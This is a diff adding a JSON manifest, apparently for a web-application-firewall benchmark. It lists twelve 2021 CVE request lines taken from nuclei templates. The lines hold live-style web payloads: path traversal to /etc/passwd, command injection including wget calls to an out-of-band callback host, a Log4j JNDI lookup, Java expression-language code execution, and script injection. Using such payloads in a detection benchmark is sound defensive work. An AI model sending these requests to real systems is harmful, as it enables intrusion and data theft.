@@ -1,0 +1,98 @@
+[
+ {
+  "tech": "T1",
+  "slot": 1,
+  "id": "CVE-2021-21805",
+  "path": "/home/user/mal/waf-content-benchmark/nuclei-templates/http/cves/2021/CVE-2021-21805.yaml",
+  "request": "requests/T1_CVE-2021-21805.txt",
+  "first_line": "GET /CVE-2021-21805/php/ping.php?hostname=|dir HTTP/1.1\r"
+ },
+ {
+  "tech": "T1",
+  "slot": 2,
+  "id": "CVE-2021-1498",
+  "path": "/home/user/mal/waf-content-benchmark/nuclei-templates/http/cves/2021/CVE-2021-1498.yaml",
+  "request": "requests/T1_CVE-2021-1498.txt",
+  "first_line": "POST /CVE-2021-1498/storfs-asup HTTP/1.1\r"
+ },
+ {
+  "tech": "T2",
+  "slot": 1,
+  "id": "CVE-2021-33766",
+  "path": "/home/user/mal/waf-content-benchmark/nuclei-templates/http/cves/2021/CVE-2021-33766.yaml",
+  "request": "requests/T2_CVE-2021-33766.txt",
+  "first_line": "GET /CVE-2021-33766/ecp/{{email}}/PersonalSettings/HomePage.aspx?showhelp=false HTTP/1.1\r"
+ },
+ {
+  "tech": "T2",
+  "slot": 2,
+  "id": "CVE-2021-39316",
+  "path": "/home/user/mal/waf-content-benchmark/nuclei-templates/http/cves/2021/CVE-2021-39316.yaml",
+  "request": "requests/T2_CVE-2021-39316.txt",
+  "first_line": "GET /CVE-2021-39316/?action=dzsap_download&link=../../../../../../../../../../../../../etc/passwd HTTP/1.1\r"
+ },
+ {
+  "tech": "T3",
+  "slot": 1,
+  "id": "CVE-2021-24227",
+  "path": "/home/user/mal/waf-content-benchmark/nuclei-templates/http/cves/2021/CVE-2021-24227.yaml",
+  "request": "requests/T3_CVE-2021-24227.txt",
+  "first_line": "GET /CVE-2021-24227/?patron_only_image=../../../../../../../../../../etc/passwd&patreon_action=serve_patron_only_image HTTP/1.1\r"
+ },
+ {
+  "tech": "T3",
+  "slot": 2,
+  "id": "CVE-2021-41291",
+  "path": "/home/user/mal/waf-content-benchmark/nuclei-templates/http/cves/2021/CVE-2021-41291.yaml",
+  "request": "requests/T3_CVE-2021-41291.txt",
+  "first_line": "GET /CVE-2021-41291/fmangersub?cpath=../../../../../../../etc/passwd HTTP/1.1\r"
+ },
+ {
+  "tech": "T4",
+  "slot": 1,
+  "id": "CVE-2021-24915",
+  "path": "/home/user/mal/waf-content-benchmark/nuclei-templates/http/cves/2021/CVE-2021-24915.yaml",
+  "request": "requests/T4_CVE-2021-24915.txt",
+  "first_line": "POST /CVE-2021-24915/wp-admin/admin.php?page=contest-gallery/index.php&users_management=true&option_id=1 HTTP/1.1\r"
+ },
+ {
+  "tech": "T4",
+  "slot": 2,
+  "id": "CVE-2021-45046",
+  "path": "/home/user/mal/waf-content-benchmark/nuclei-templates/http/cves/2021/CVE-2021-45046.yaml",
+  "request": "requests/T4_CVE-2021-45046.txt",
+  "first_line": "GET /CVE-2021-45046/?x=${jndi:ldap://127.0.0.1#.${hostName}.{{interactsh-url}}/a} HTTP/1.1\r"
+ },
+ {
+  "tech": "T5",
+  "slot": 1,
+  "id": "CVE-2021-32305",
+  "path": "/home/user/mal/waf-content-benchmark/nuclei-templates/http/cves/2021/CVE-2021-32305.yaml",
+  "request": "requests/T5_CVE-2021-32305.txt",
+  "first_line": "GET /CVE-2021-32305/search.php?search=%22;wget+http%3A%2F%2F{{interactsh-url}}%27;%22 HTTP/1.1\r"
+ },
+ {
+  "tech": "T5",
+  "slot": 2,
+  "id": "CVE-2021-21479",
+  "path": "/home/user/mal/waf-content-benchmark/nuclei-templates/http/cves/2021/CVE-2021-21479.yaml",
+  "request": "requests/T5_CVE-2021-21479.txt",
+  "first_line": "GET /CVE-2021-21479/Schemas/$%7B''.class.forName('javax.script.ScriptEngineManager').newInstance().getEngineByName('js').eval('java.lang.Runtime.getRuntime().exec(\\ HTTP/1.1\r"
+ },
+ {
+  "tech": "T6",
+  "slot": 1,
+  "id": "CVE-2021-32853",
+  "path": "/home/user/mal/waf-content-benchmark/nuclei-templates/http/cves/2021/CVE-2021-32853.yaml",
+  "request": "requests/T6_CVE-2021-32853.txt",
+  "first_line": "GET /CVE-2021-32853/widgets/knowledgebase?topicId=%3C%2Fscript%3E%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E HTTP/1.1\r"
+ },
+ {
+  "tech": "T6",
+  "slot": 2,
+  "id": "CVE-2021-33544",
+  "path": "/home/user/mal/waf-content-benchmark/nuclei-templates/http/cves/2021/CVE-2021-33544.yaml",
+  "request": "requests/T6_CVE-2021-33544.txt",
+  "first_line": "GET /CVE-2021-33544//uapi-cgi/certmngr.cgi?action=createselfcert&local=anything&country=AA&state=%24(wget%20http://{{interactsh-url}})&organization=anything&organizationunit=anything&commonname=anything&days=1&type=anything HTTP/1.1\r"
+ }
+]
